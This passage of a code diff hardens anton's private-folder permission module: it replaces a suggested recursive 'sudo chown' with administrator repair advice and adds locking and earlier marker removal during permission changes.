@@ -29,6 +29,7 @@ from __future__ import annotations
 
 import errno
 import functools
+import hashlib
 import logging
 import ntpath
 import os
@@ -40,6 +41,7 @@ import stat
 import subprocess
 import sys
 import tempfile
+import threading
 import time
 import unicodedata
 from collections import deque
@@ -51,7 +53,7 @@ from enum import Enum
 from pathlib import Path
 from typing import Any, BinaryIO, NamedTuple
 
-from pydantic import BaseModel, ConfigDict, Field, ValidationError, field_serializer
+from pydantic import BaseModel, ConfigDict, Field, ValidationError, field_validator
 
 from anton.utils.account_directory import Exposure, exposure, is_administrator, is_another_account
 from anton.utils.nofollow import opened_dir_nofollow
@@ -102,12 +104,10 @@ HARD_LINKS_CUT_MARKER = ".hard-links-cut"
 PRIVATE_TREE_MARKER = ".private-tree-checked"
 #: A marker is a few dozen bytes; a larger file at its name is no marker.
 #: cowork-server's ``_MARKER_MAX_BYTES`` is the same bound.
-_MARKER_MAX_BYTES = 4096
+_MARKER_MAX_BYTES = 256
 
-#: The command that gives the user every entry root left in ``~/.anton``.
-#: The trailing slash makes chown follow a ``~/.anton`` that is the user's
-#: link, which ``chown -R`` alone would change instead of the folder.
-CHOWN_COMMAND = 'sudo chown -R "$USER" ~/.anton/'
+# A recursive change can cross a mount or affect every name of a hard link.
+OWNERSHIP_ADVICE = "Ask an administrator to verify each entry and repair its ownership individually"
 
 
 class _MarkerBody(BaseModel):
@@ -120,13 +120,17 @@ class _MarkerBody(BaseModel):
     JavaScript's ``toISOString`` writes it, so anton writes it that way too.
     """
 
-    model_config = ConfigDict(populate_by_name=True)
+    model_config = ConfigDict(extra="forbid")
 
-    tightened_at: datetime = Field(alias="tightenedAt", strict=True)
+    tightened_at: str = Field(
+        alias="tightenedAt", pattern=r"^[0-9]{4}-[0-9]{2}-[0-9]{2}T[0-9]{2}:[0-9]{2}:[0-9]{2}\.[0-9]{3}Z$"
+    )
 
-    @field_serializer("tightened_at")
-    def _as_cowork_writes_it(self, value: datetime) -> str:
-        return value.astimezone(timezone.utc).isoformat(timespec="milliseconds").replace("+00:00", "Z")
+    @field_validator("tightened_at")
+    @classmethod
+    def _valid_instant(cls, value: str) -> str:
+        datetime.fromisoformat(value[:-1])
+        return value
 
 
 def _marker_names(marker: str) -> tuple[str, str]:
@@ -200,33 +204,7 @@ def _has_other_names(st: os.stat_result) -> bool:
 
 
 def _another_account(shown: object, *, uid: int | None = None, at_home: bool = False, other_names: bool = False) -> str:
-    """Why an entry another account owns is refused, and what to do about it.
-
-    ``uid`` 0 is root, which owns what ``sudo anton`` left behind, so the
-    message names that case, and it names an administrator as one, never as
-    another account (`_owner_named`). In ``~/.anton`` (``at_home``), root's
-    entry that the checks still refuse, such as a named pipe, gets the
-    command that makes everything there the user's (`CHOWN_COMMAND`): the
-    user can't remove an entry from a folder of root's. Anywhere else, such
-    as in a project's ``.anton``, where that command would be wrong, and for
-    an administrator's entry, the message says to remove the entry or make it
-    the user's. In ``~/.anton`` that message adds "with sudo if root owns
-    the folder that holds it": a folder of root's there, such as one the
-    checks keep or one that stopped the scratchpad's removal, can hold
-    another account's entry, which the user can't remove without sudo. A
-    folder in ``~/.anton`` that `make_private_dir` finds
-    root's, such as the ``data_vault`` that running anton with sudo can
-    leave, is at home too. A followed link's target gets the link's message
-    instead (`_link_to_a_folder_not_the_users`).
-
-    An entry with more than one name (``other_names``, `_has_other_names`)
-    gets neither, whoever owns it. Another account may have made its other
-    name, as any account can on macOS in a folder it can write, for a file
-    such as ``/etc/sudoers``, and chown changes the owner at every name, so
-    the command would give the user that file too. The message says to
-    delete the name, with sudo in ``~/.anton`` when root owns the folder that
-    holds it, and to change no owner.
-    """
+    """Explain why the entry is refused. Changing a multi-name file would affect every name."""
     if other_names:
         owner = _owner_named(uid)
         where = ", with sudo if root owns the folder that holds it," if at_home else ","
@@ -239,7 +217,7 @@ def _another_account(shown: object, *, uid: int | None = None, at_home: bool = F
     if uid == 0 and at_home:
         return (
             f"{shown} belongs to root, as running anton with sudo can leave it, so anton won't use it. "
-            f"Run {CHOWN_COMMAND} to make it yours, then try again"
+            f"{OWNERSHIP_ADVICE}, then try again"
         )
     owner = "root, as running anton with sudo can leave it," if uid == 0 else f"{_owner_named(uid)},"
     remove = "Remove it, with sudo if root owns the folder that holds it," if at_home else "Remove it,"
@@ -259,8 +237,7 @@ def _in_home_anton(path: Path) -> bool:
     entry. A real path that is the home folder or holds it, as a link of
     ``~/.anton`` to ``/home`` or ``/`` gives, is no top: every entry of the
     home folder would sit in ``~/.anton`` by it, and a refusal there would
-    give `CHOWN_COMMAND`, which would then change the owner of every entry
-    below that folder, other accounts' homes included.
+    give inappropriate recovery advice for unrelated files.
     """
     if _IS_WINDOWS:
         return False
@@ -320,6 +297,7 @@ class SecondNameKept(PrivateFolderRefused):
     """
 
     def __init__(self, *, path: Path, shown: object, cause: OSError) -> None:
+        self.cause_errno = cause.errno
         reason = cause.strerror or str(cause)
         if _IS_WINDOWS and cause.errno == errno.EACCES:
             what_to_do = (
@@ -463,17 +441,17 @@ def require_private_home(*, home: Path) -> None:
     Each call first forgets the entries an earlier call recorded as root's
     that root or an administrator no longer owns, or that are gone
     (`_forget_root_leftovers_since_changed`), so a long-lived host whose
-    user ran the chown reads and saves them again from its next call, and
+    user repaired ownership reads and saves them again from its next call, and
     walks the folder again once nothing unread is left in it.
     """
+    if home.name != ".anton":
+        raise PrivateFolderRefused(errno.EINVAL, "Expected an Anton home directory", str(home))
     _forget_root_leftovers_since_changed(home=home)
-    closed_this_run = require_private_dir(
-        path=home, follow_link=True, marker=anton_dir_marker(base=home.parent, at_home=True)
-    )
-    # Imported here: anton.workspace imports this module.
+    # Imported here because anton.workspace imports this module.
     from anton.workspace import check_anton_dir
 
-    check_anton_dir(base=home.parent, at_home=True, closed_this_run=closed_this_run)
+    with private_anton_dir(base=home.parent, at_home=True) as closed_this_run:
+        check_anton_dir(base=home.parent, at_home=True, closed_this_run=closed_this_run)
 
 
 #: Whether the host asked for private folders. The CLI does when it starts,
@@ -481,13 +459,23 @@ def require_private_home(*, home: Path) -> None:
 #: `anton.core.runtime.build_chat_session`. The writers that only add a file
 #: to ``~/.anton`` (a custom engine, the default data vault and the
 #: installation id) follow it through `host_anton_home`.
-_private_home_requested = False
+_private_home_requested: bool | None = None
+_policy_lock = threading.Lock()
+_migration_lock = threading.RLock()
 
 
 def set_private_home(*, enabled: bool) -> None:
     """Record whether the host wants ``~/.anton`` private to the user."""
     global _private_home_requested
-    _private_home_requested = enabled
+    with _policy_lock:
+        if _private_home_requested is not None and _private_home_requested != enabled:
+            raise ValueError("All Anton sessions in this process must use the same private_workspace policy")
+        _private_home_requested = enabled
+
+
+def private_home_requested() -> bool:
+    """The host's private workspace policy, fixed for this process once selected."""
+    return _private_home_requested is True
 
 
 def host_anton_home() -> Path:
@@ -505,8 +493,37 @@ def host_anton_home() -> Path:
     return home
 
 
+@contextmanager
+def private_anton_dir(*, base: Path, at_home: bool) -> Iterator[bool]:
+    """Hold the directory lock through validation, migration and marker publication."""
+    marker = anton_dir_marker(base=base, at_home=at_home)
+    with _migration_lock, ExitStack() as held:
+        yield require_private_dir(
+            path=marker.folder, windows_acl=not at_home, follow_link=at_home, marker=marker, held=held
+        )
+
+
+def _lock_migration(fd: int) -> None:
+    """Coordinate with other Anton and cowork-server processes until the descriptor closes."""
+    import fcntl
+
+    try:
+        fcntl.flock(fd, fcntl.LOCK_EX)
+    except OSError as exc:
+        # Some network filesystems cannot lock directories. The process lock
+        # still serializes local sessions, and markers are invalidated first.
+        if exc.errno not in (errno.ENOSYS, errno.ENOTSUP, errno.EOPNOTSUPP, errno.EINVAL):
+            raise
+        _log.warning("This filesystem cannot lock directories during migration")
+
+
 def require_private_dir(
-    *, path: Path, windows_acl: bool = False, follow_link: bool = False, marker: WalkMarker | None = None
+    *,
+    path: Path,
+    windows_acl: bool = False,
+    follow_link: bool = False,
+    marker: WalkMarker | None = None,
+    held: ExitStack | None = None,
 ) -> bool:
     """Refuse private persistence when the folder cannot be protected.
 
@@ -519,15 +536,10 @@ def require_private_dir(
     open to other accounts until now, so what it holds may be newer than any
     marker in it (`check_private_tree_once`).
 
-    ``marker`` is the one-time walk's marker in the folder. On Windows the
-    user's own marker is removed just before the folder gets the owner-only
-    list (`_protect_windows_dir`), so a refusal after the list, raised here
-    or by the caller, leaves none for the next call, which finds the list in
-    place, to take. On macOS and Linux `anton.workspace.check_anton_dir`
-    removes it once this returns: between the chmod and that removal, anton
-    only reads the folder's new mode back and closes the folder.
+    Remove stale markers before restricting access. A failed removal must
+    leave the old permissions visible so that every retry repeats the check.
     """
-    pinned = _pin_private_dir(path=path, windows_acl=windows_acl, follow_link=follow_link, marker=marker)
+    pinned = _pin_private_dir(path=path, windows_acl=windows_acl, follow_link=follow_link, marker=marker, held=held)
     if not pinned.private:
         raise PrivateFolderRefused(
             errno.EACCES,
@@ -562,10 +574,7 @@ def make_private_dir(*, path: Path, windows_acl: bool = False, follow_link: bool
     whose owner Windows won't tell, and for one that couldn't take the
     owner-only list; for a followed link's target another account, root or
     an administrator owns, or whose owner Windows won't tell, the message
-    tells the user to remove the link, or, for a link root or an
-    administrator made in ``~/.anton``, to run `CHOWN_COMMAND` and then
-    delete it (`_link_to_a_folder_not_the_users`). A folder of root's in
-    ``~/.anton`` names that command too (`_another_account`). It lets any
+    asks the user or an administrator to verify the link. It lets any
     other OSError, such as EMFILE, EIO or EROFS, through: those say nothing
     about whose folder it is.
 
@@ -598,7 +607,9 @@ _NOT_PRIVATE = _Pinned(private=False, closed=False)
 _UNCHANGED = _Pinned(private=True, closed=False)
 
 
-def _pin_private_dir(*, path: Path, windows_acl: bool, follow_link: bool, marker: WalkMarker | None) -> _Pinned:
+def _pin_private_dir(
+    *, path: Path, windows_acl: bool, follow_link: bool, marker: WalkMarker | None, held: ExitStack | None = None
+) -> _Pinned:
     """`make_private_dir`, also reporting whether this call closed the folder.
 
     ``marker`` is `require_private_dir`'s.
@@ -616,7 +627,7 @@ def _pin_private_dir(*, path: Path, windows_acl: bool, follow_link: bool, marker
                 # The list's owner check covers the other targets.
                 _require_windows_owner(path=target, shown=path, st=os.lstat(target))
             return _pin_private_dir(
-                path=target, windows_acl=windows_acl or outside_profile, follow_link=False, marker=marker
+                path=target, windows_acl=windows_acl or outside_profile, follow_link=False, marker=marker, held=held
             )
         except _OwnedByAnotherAccount as exc:
             raise _link_to_a_folder_not_the_users(path=path, target=target, uid=exc.uid, filename=exc.filename) from exc
@@ -650,12 +661,32 @@ def _pin_private_dir(*, path: Path, windows_acl: bool, follow_link: bool, marker
             _warn_modes_not_kept(path=path, cause="owner_not_kept")
             return _UNCHANGED
         raise _OwnedByAnotherAccount(path=path, shown=path, uid=st.st_uid, at_home=_in_home_anton(path))
-    if stat.S_IMODE(st.st_mode) == PRIVATE_DIR_MODE:
+    if marker is None and stat.S_IMODE(st.st_mode) == PRIVATE_DIR_MODE:
         return _UNCHANGED
     try:
-        with opened_dir_nofollow(path.parent, (path.name,)) as fd:
-            if not os.path.samestat(os.fstat(fd), st):
+        with ExitStack() as local:
+            fd = (held or local).enter_context(opened_dir_nofollow(path.parent, (path.name,), list_entries=True))
+            assert fd is not None
+            if marker is not None:
+                _lock_migration(fd)
+            # Another process may have completed the migration while we waited.
+            opened = os.fstat(fd)
+            if (
+                opened.st_uid != os.getuid()
+                or not os.path.samestat(opened, st)
+                or (marker is not None and not os.path.samestat(opened, os.lstat(path)))
+            ):
                 return _NOT_PRIVATE
+            if stat.S_IMODE(opened.st_mode) == PRIVATE_DIR_MODE:
+                return _UNCHANGED
+            if marker is not None:
+                root = _TreeFolder(path=marker.folder, fd=fd, st=opened)
+                _drop_markers(
+                    folder=root,
+                    names=_marker_names(marker.name),
+                    shown_from=marker.shown_from,
+                    owners=_Owners(folder=marker.folder, opened=root, before_chmod=True),
+                )
             if not _set_owner_only_mode(fd=fd, path=path, mode=PRIVATE_DIR_MODE):
                 return _UNCHANGED
             return _Pinned(private=True, closed=True)
@@ -672,29 +703,7 @@ def _pin_private_dir(*, path: Path, windows_acl: bool, follow_link: bool, marker
 def _link_to_a_folder_not_the_users(
     *, path: Path, target: Path, uid: int | None, filename: str | None
 ) -> PrivateFolderRefused:
-    """Why `make_private_dir` refuses the followed link ``path``, whose target ``target`` the account ``uid`` owns.
-
-    That folder is not the user's to change, so anton can neither make it
-    private nor save into it. The message names its owner: root or an
-    administrator (`anton.utils.account_directory.is_administrator`), who
-    are not another account, or another account. The user's own link is
-    theirs to remove, so the message says to remove it. A link that root or
-    an administrator made in ``~/.anton``, such as the ``data_vault`` link
-    the walk keeps when it leads to root's folder (`_resolve_roots_link`),
-    may sit where the user can't remove it, so the message gives the command
-    that makes everything there the user's (`CHOWN_COMMAND`) and then says
-    to delete the link, as `_roots_link_refused` does. That holds only for a
-    link whose folder is ``~/.anton`` or one in it, and never for
-    ``~/.anton`` itself, even where it leads to a folder that holds the
-    home folder, such as ``/home``, below which the home folder, and so the
-    link's own folder, then sits. ``~/.anton`` itself, as root's or an
-    administrator's link, sits in the home folder, which the user can
-    remove it from, and the command's trailing slash would follow it and
-    give the user the folder it leads to, such as a system folder or every
-    account's home, so that link gets the message to remove it. ``uid`` is None on Windows,
-    where the owner is a SID. ``filename`` is the refused folder's, as
-    `_OwnedByAnotherAccount` gave it.
-    """
+    """Explain how to replace a link safely, leaving the target's ownership alone."""
     owner = _owner_named(uid)
     try:
         maker = None if _IS_WINDOWS else os.lstat(path).st_uid
@@ -711,8 +720,7 @@ def _link_to_a_folder_not_the_users(
         return PrivateFolderRefused(
             errno.EACCES,
             f"{path} is a link {made_by} made in ~/.anton to {target}, which belongs to {owner}, so anton can't "
-            f"save into it. Run {CHOWN_COMMAND} to make the link yours, then delete it to let anton make a private "
-            "folder",
+            "save into it. Ask an administrator to verify and replace this link without changing the target",
             filename,
         )
     return PrivateFolderRefused(
@@ -806,9 +814,11 @@ def _mkdir_unless_taken(*, path: Path) -> None:
     """
     try:
         os.mkdir(path, PRIVATE_DIR_MODE)
-    except OSError:
-        if not os.path.lexists(path):
-            raise
+    except OSError as exc:
+        try:
+            os.lstat(path)
+        except FileNotFoundError:
+            raise exc from None
 
 
 def _keeps_no_owner(*, path: Path, st: os.stat_result) -> bool:
@@ -1089,6 +1099,16 @@ def _darwin_filesystem_type(dir_fd: int) -> str | None:
 _WARNED_MODES_NOT_KEPT: set[str] = set()
 
 
+def modes_not_kept(path: Path) -> bool:
+    """Whether this process observed a filesystem without private modes at this location."""
+    if os.path.normcase(os.path.abspath(path)) not in _WARNED_MODES_NOT_KEPT:
+        return False
+    try:
+        return not _IS_WINDOWS and stat.S_IMODE(path.stat().st_mode) != PRIVATE_DIR_MODE
+    except OSError:
+        return False
+
+
 def _warn_modes_not_kept(*, path: Path, cause: str) -> None:
     """Warn once per folder that its filesystem keeps no private permissions."""
     key = os.path.normcase(os.path.abspath(path))
@@ -1145,6 +1165,7 @@ def _publish_private(
     path: Path,
     content: str | Callable[[BinaryIO], None],
     mode: int | None = PRIVATE_FILE_MODE,
+    temps: dict[str, list[str]] | None = None,
     accept: Callable[[Path], bool] | None = None,
 ) -> bool:
     """Write ``content`` to a temp file beside ``path``, then move it over ``path``.
@@ -1156,7 +1177,7 @@ def _publish_private(
     (`_replace_on_windows`), as a rename does on POSIX. ``accept`` is
     `write_private_text`'s; returns whether ``path`` was replaced.
     """
-    _sweep_stale_temps(folder=path.parent, name=path.name)
+    _sweep_stale_temps(folder=path.parent, name=path.name, temps=temps)
     if mode is None:
         fd, temporary = _new_temp_under_umask(path)
     else:
@@ -1183,6 +1204,9 @@ def _publish_private(
 
 
 def _temp_prefix(name: str) -> str:
+    # Keep space for the random part even near the filesystem component limit.
+    if len(os.fsencode(name)) > 180:
+        name = hashlib.sha256(os.fsencode(name)).hexdigest()[:24]
     return f"{name}.anton-write-"
 
 
@@ -1198,7 +1222,9 @@ def _new_temp_under_umask(path: Path) -> tuple[int, str]:
     return os.open(temporary, flags, 0o666), temporary
 
 
-def _publish_private_at(*, dir_fd: int, folder: Path, name: str, st: os.stat_result, mode: int) -> None:
+def _publish_private_at(
+    *, dir_fd: int, folder: Path, name: str, st: os.stat_result, mode: int, temps: dict[str, list[str]] | None
+) -> None:
     """`_publish_private` for the entry ``name`` in the folder open at ``dir_fd``, on macOS and Linux.
 
     The old temps are swept, the temp is made (O_EXCL, O_NOFOLLOW), given
@@ -1207,7 +1233,7 @@ def _publish_private_at(*, dir_fd: int, folder: Path, name: str, st: os.stat_res
     by then. ``folder`` names it for a warning. cowork-server's walk cuts a
     second name the same way.
     """
-    _sweep_stale_temps(folder=dir_fd, name=name)
+    _sweep_stale_temps(folder=dir_fd, name=name, temps=temps)
     temporary = f"{_temp_prefix(name)}{secrets.token_hex(8)}.tmp"
     flags = os.O_WRONLY | os.O_CREAT | os.O_EXCL | _O_NOFOLLOW | _O_CLOEXEC
     fd = os.open(temporary, flags, PRIVATE_FILE_MODE, dir_fd=dir_fd)
@@ -1241,29 +1267,33 @@ def _give_copy_mode(*, fd: int, mode: int, folder: Path) -> None:
         _warn_modes_not_kept(path=folder, cause=errno.errorcode.get(exc.errno, "unknown"))
 
 
-def _sweep_stale_temps(*, folder: Path | int, name: str) -> None:
-    """Remove abandoned Anton write files for this destination; ordinary project files keep their names."""
-    prefix = _temp_prefix(name)
-    cutoff = time.time() - _STALE_TEMP_SECONDS
-    # A listing by descriptor gives each entry's bare name as its path.
-    dir_fd = folder if isinstance(folder, int) else None
-    try:
-        with os.scandir(folder) as listing:
-            entries = list(listing)
-    except FileNotFoundError:
-        return
-    for entry in entries:
-        found = entry.name
-        if not found.startswith(prefix) or not re.fullmatch(
-            r"(?:[a-z0-9_]{8}|[0-9a-f]{16})\.tmp", found[len(prefix) :]
-        ):
-            continue
+def _temporary_names(names: Iterable[str]) -> dict[str, list[str]]:
+    """Index abandoned-write candidates once per directory during the walk."""
+    found: dict[str, list[str]] = {}
+    for name in names:
+        stem, separator, suffix = name.rpartition(".anton-write-")
+        if separator and re.fullmatch(r"(?:[a-z0-9_]{8}|[0-9a-f]{16})\.tmp", suffix):
+            found.setdefault(stem + separator, []).append(name)
+    return found
+
+
+def _sweep_stale_temps(*, folder: Path | int, name: str, temps: dict[str, list[str]] | None = None) -> None:
+    """Remove abandoned Anton write files for this destination only."""
+    if temps is None:
         try:
-            st = entry.stat(follow_symlinks=False)
+            temps = _temporary_names(os.listdir(folder))
+        except FileNotFoundError:
+            return
+    cutoff = time.time() - _STALE_TEMP_SECONDS
+    dir_fd = folder if isinstance(folder, int) else None
+    for found in temps.get(_temp_prefix(name), ()):
+        path = found if isinstance(folder, int) else folder / found
+        try:
+            st = os.stat(path, dir_fd=dir_fd, follow_symlinks=False)
             if stat.S_ISREG(st.st_mode) and st.st_mtime < cutoff:
-                os.unlink(entry.path, dir_fd=dir_fd)
+                os.unlink(path, dir_fd=dir_fd)
         except OSError:
-            # Gone already, or not this user's to remove: it never blocks the write.
+            # Gone already, or not this user's to remove.
             continue
 
 
@@ -1290,7 +1320,7 @@ def is_own_hard_link(st: os.stat_result) -> bool:
         return False
 
 
-def cut_extra_names(*, path: Path, st: os.stat_result) -> None:
+def cut_extra_names(*, path: Path, st: os.stat_result, temps: dict[str, list[str]] | None = None) -> None:
     """Rewrite the file at ``path`` as a new single-name file with the same bytes.
 
     Another name of the file, which another account may hold, keeps the old
@@ -1300,7 +1330,10 @@ def cut_extra_names(*, path: Path, st: os.stat_result) -> None:
     swapped in since is refused.
     """
     _publish_private(
-        path=path, content=lambda into: _copy_same_file(path=path, st=st, into=into), mode=_single_name_mode(st)
+        path=path,
+        content=lambda into: _copy_same_file(path=path, st=st, into=into),
+        mode=_single_name_mode(st),
+        temps=temps,
     )
 
 
@@ -1482,7 +1515,7 @@ def _keep_root_leftover(*, path: Path, shown: str, unread: bool) -> None:
     """Record an entry of root's that a check of ``~/.anton`` left as it is (`root_leftovers`).
 
     A warning names each entry the first time it is recorded, with the
-    command that makes it the user's, unless a folder above it is recorded
+    recovery advice, unless a folder above it is recorded
     already, as `root_leftovers` lists them. The CLI's start names them on
     the screen (`anton.cli._say_what_root_left`); the warning is what names
     them for a host that uses anton as a library, such as cowork-server, in
@@ -1500,9 +1533,8 @@ def _keep_root_leftover(*, path: Path, shown: str, unread: bool) -> None:
     leftover = RootLeftover(path=path, shown=shown, unread=unread or (recorded is not None and recorded.unread))
     if recorded != leftover and not _below_a_root_leftover(key):
         _log.warning(
-            "Left an entry root or an administrator owns in ~/.anton as it is: %s. To make it yours, run: "
-            + CHOWN_COMMAND,
-            shown,
+            "Left an entry root or an administrator owns in ~/.anton as it is: %s. " + OWNERSHIP_ADVICE,
+            _shown_in_one_line(shown),
             extra={"event": "root_entries_kept", "reason": "unreadable" if unread else "root_owned"},
         )
     _ROOT_LEFTOVERS[key] = leftover
@@ -1513,7 +1545,7 @@ def _forget_root_leftovers_since_changed(*, home: Path) -> None:
 
     A host such as cowork-server keeps one process across many calls into
     ``~/.anton`` (`require_private_home`), and the user may give the entries
-    to themselves with `CHOWN_COMMAND` in between. A record kept past that
+    to themselves in between. A record kept past that
     would keep the entry unread, and a save into it refused, until the host
     restarts. An entry another account owns now is forgotten too: the checks
     that follow refuse it. One whose lstat fails for another reason, such as
@@ -1573,26 +1605,12 @@ def _note_roots_link_out(*, path: Path, shown: str) -> None:
 
 
 def roots_links_out() -> list[str]:
-    """How messages name each link of root's or an administrator's that the check of the entries anton reads in ``~/.anton`` took, and that leads outside it to an entry that is not the user's.
-
-    An example is ``~/.anton/skills -> /opt/skills``, a library an
-    administrator installed. `CHOWN_COMMAND` makes such a link the user's,
-    and the check takes the user's own link only when it leads to the
-    user's own entry, so the next start would refuse ``~/.anton`` for it.
-    The CLI's start line names these links beside the command
-    (`anton.cli._say_what_root_left`), so the user can delete or replace
-    them first.
-    """
+    """The administrator-owned links to outside entries that must keep their original ownership."""
     return [shown for _key, shown in sorted(_ROOTS_LINKS_OUT.items())]
 
 
 def root_leftovers() -> list[RootLeftover]:
-    """The entries of root's, and the links of an administrator's, that this process's checks of ``~/.anton`` left as they are, each below no other one.
-
-    `CHOWN_COMMAND` gives them all to the user, so an entry inside a folder
-    already listed is not listed again. The CLI's start names them
-    (`anton.cli._say_what_root_left`).
-    """
+    """Skipped or retained administrator-owned entries, omitting descendants of a listed folder."""
     return [leftover for key, leftover in sorted(_ROOT_LEFTOVERS.items()) if not _below_a_root_leftover(key)]
 
 
@@ -1608,7 +1626,7 @@ def left_unread(path: Path) -> bool:
     Every reader of such an entry, or of anything in it, treats it as
     absent, such as the settings' ``.env`` chain (`anton.config.settings`)
     and, when ``~/.anton`` is also the working folder's ``.anton``, the
-    history stores (`anton.memory.store`, `anton.memory.learnings`). Every
+    history stores (`anton.memory.history_store`, `anton.memory.learnings`). Every
     writer that would read it first refuses (`root_leftover_refused`). The
     entry is compared as `anton_dir_refused` compares a folder, by its
     parent's real path plus its own name, and so is each folder above it,
@@ -1671,7 +1689,7 @@ def root_leftover_refused(*, path: Path) -> PrivateFolderRefused:
     return PrivateFolderRefused(
         errno.EACCES,
         f"{shown} belongs to root or an administrator, as running anton with sudo can leave it, and anton doesn't "
-        f"read it, so it won't change it either. To make it yours, run: {CHOWN_COMMAND}",
+        f"read it, so it won't change it either. {OWNERSHIP_ADVICE}",
         str(path),
     )
 
@@ -1775,12 +1793,16 @@ class _Owners:
     while the walk runs can point at another folder.
     """
 
-    def __init__(self, *, folder: Path, opened: _TreeFolder | None = None) -> None:
+    def __init__(
+        self, *, folder: Path, opened: _TreeFolder | None = None, before_chmod: bool = False
+    ) -> None:
         self._folder = folder
         self._opened = opened
         self._acls_kept: bool | None = None
         self._recorded: bool | None = None
-        self._modes_kept: bool | None = None
+        # Until chmod has been attempted, a wide directory proves nothing about
+        # mode support. Preserve user data with group bits at a marker name.
+        self._modes_kept: bool | None = True if before_chmod else None
         self._user_sid: str | None = None
         self._groups: frozenset[int] | None = None
         self._fuse: frozenset[int] | None = None
@@ -2101,7 +2123,7 @@ class OwnEntryCheck:
       folder from elsewhere bind-mounted at ``~/.anton/skills``
       (`_on_the_folders_mount`). Root's folder or file there that the
       check keeps is neither copied nor recorded (`root_leftovers`), since
-      `CHOWN_COMMAND` would change what the mount holds, whose names sit
+      an ownership change would affect what the mount holds, whose names sit
       outside the folder. One it passes over, such as root's mounted folder
       the user can't read, is recorded like any other, below.
 
@@ -2128,8 +2150,7 @@ class OwnEntryCheck:
     folder, such as ``~/.anton/skills -> /opt/skills``, is kept only with
     everything below it (`_judge_folder_outside`), so an entry `require`
     reaches through it there passes without another check: nothing there is
-    copied or recorded, and ``sudo chown -R`` on ``~/.anton`` doesn't reach
-    it. Root's or an administrator's link with a second name is refused as
+    copied or recorded. Root's or an administrator's link with a second name is refused as
     the walk refuses it, with the message that says to delete that name and
     change no owner (`_another_account`).
 
@@ -2675,8 +2696,7 @@ def check_private_tree_once(
     restore can leave it, so what it holds may be newer than the marker. Such
     a marker is removed before the walk starts (`drop_tree_markers`, which
     `anton.workspace.check_anton_dir` also runs before its named-entry
-    check, and `require_private_dir` on Windows just before it applies the
-    owner-only list), so a walk that refuses the folder or can't finish
+    check, and `require_private_dir` before changing permissions), so a walk that refuses the folder or can't finish
     leaves none, and the next visit, which finds the folder private
     already, walks again.
     A marker that can't be read or removed refuses the folder with a message
@@ -2706,6 +2726,11 @@ def check_private_tree_once(
                 return
             _WALKED_PAST_UNREAD.discard(walked)
             _WALKED_THROUGH_STICKY.pop(walked, None)
+        # Even in a private folder the walk can turn a hard-linked old
+        # marker into a single-name 0600 file. Remove only the marker name
+        # before that can happen, keeping the outside name unchanged.
+        if not closed_this_run:
+            _drop_markers(folder=root, names=names, shown_from=shown_from, owners=owners)
         removal_passed_over = bool(rebuilt_folders) and _remove_folders_others_could_write(
             root=root, names=rebuilt_folders, shown_from=shown_from, owners=owners
         )
@@ -2784,6 +2809,7 @@ class _TreeFolder:
         self.path = path
         self.st = st
         self._fd = fd
+        self._temps: dict[str, list[str]] | None = None
 
     @property
     def fd(self) -> int | None:
@@ -2795,7 +2821,9 @@ class _TreeFolder:
         return _long_path(self.path / name)
 
     def names(self) -> list[str]:
-        return sorted(os.listdir(_long_path(self.path) if self._fd is None else self._fd))
+        entries = sorted(os.listdir(_long_path(self.path) if self._fd is None else self._fd))
+        self._temps = _temporary_names(entries)
+        return entries
 
     def lstat(self, name: str) -> os.stat_result:
         if self._fd is None:
@@ -2829,9 +2857,11 @@ class _TreeFolder:
         other name on the user's file. Windows cuts the file by its path.
         """
         if self._fd is None:
-            cut_extra_names(path=self.entry(name), st=st)
+            cut_extra_names(path=self.entry(name), st=st, temps=self._temps)
             return
-        _publish_private_at(dir_fd=self._fd, folder=self.path, name=name, st=st, mode=_single_name_mode(st))
+        _publish_private_at(
+            dir_fd=self._fd, folder=self.path, name=name, st=st, mode=_single_name_mode(st), temps=self._temps
+        )
 
     def child(self, name: str, st: os.stat_result) -> _TreeFolder | None:
         """The folder ``name``, whose lstat is ``st``, opened; None when another entry has taken its name since.
@@ -2876,7 +2906,7 @@ def _opened_tree(*, folder: Path, shown_from: Path) -> Iterator[_TreeFolder]:
     real = Path(os.path.realpath(folder))
     with ExitStack() as stack:
         try:
-            fd = stack.enter_context(opened_dir_nofollow(real.parent, (real.name,)))
+            fd = stack.enter_context(opened_dir_nofollow(real.parent, (real.name,), list_entries=True))
             st = os.fstat(fd)
         except OSError as exc:
             raise _walk_unfinished(path=folder, shown_from=shown_from, cause=exc) from exc
@@ -2890,8 +2920,7 @@ def drop_tree_markers(*, folder: Path, shown_from: Path, marker: str) -> None:
     The folder was open to other accounts until now, so the marker no longer
     says what it holds. `anton.workspace.check_anton_dir` calls this before
     anything that can refuse the folder, its named-entry check included, and
-    on Windows `_protect_windows_dir` already called it just before it
-    applied the owner-only list, so a refusal leaves no marker for the next
+    `require_private_dir` already invalidated markers before changing access, so a refusal leaves no marker for the next
     visit, which finds the folder private already, to take: that visit walks
     it (`check_private_tree_once`). The folder is opened as the walk opens it,
     past a link the user's ``~/.anton`` may be. A folder that can't be
@@ -2903,7 +2932,9 @@ def drop_tree_markers(*, folder: Path, shown_from: Path, marker: str) -> None:
         _drop_markers(folder=root, names=_marker_names(marker), shown_from=shown_from, owners=owners)
 
 
-def _drop_markers(*, folder: _TreeFolder, names: tuple[str, ...], shown_from: Path, owners: _Owners) -> None:
+def _drop_markers(
+    *, folder: _TreeFolder, names: tuple[str, ...], shown_from: Path, owners: _Owners
+) -> None:
     """Remove the user's own marker at each of ``names`` in ``folder``, which this run had to close.
 
     It no longer says what the folder holds, so none counts until a walk
@@ -2913,8 +2944,16 @@ def _drop_markers(*, folder: _TreeFolder, names: tuple[str, ...], shown_from: Pa
     """
     for name in names:
         try:
-            if _holds_own_marker(folder=folder, name=name, shown_from=shown_from, owners=owners):
+            if _holds_own_marker(
+                folder=folder, name=name, shown_from=shown_from, owners=owners, remove=True
+            ):
                 folder.unlink(name)
+                if folder.fd is not None:
+                    try:
+                        os.fsync(folder.fd)
+                    except OSError as exc:
+                        if exc.errno not in (errno.EINVAL, errno.ENOTSUP, errno.EOPNOTSUPP):
+                            raise
         except FileNotFoundError:
             continue
         except PrivateFolderRefused:
@@ -3196,19 +3235,12 @@ def _link_not_confirmed(*, path: Path, shown: str) -> PrivateFolderRefused:
 
 
 def _roots_link_refused(*, path: Path, shown: str, uid: int) -> PrivateFolderRefused:
-    """Why ``~/.anton`` is refused for a link root or an administrator made there that another account could steer (`_RootLink.REFUSED`).
-
-    The link sits in a folder of root's or of the user's, and the user can't
-    remove an entry from root's folder, so the message gives the command
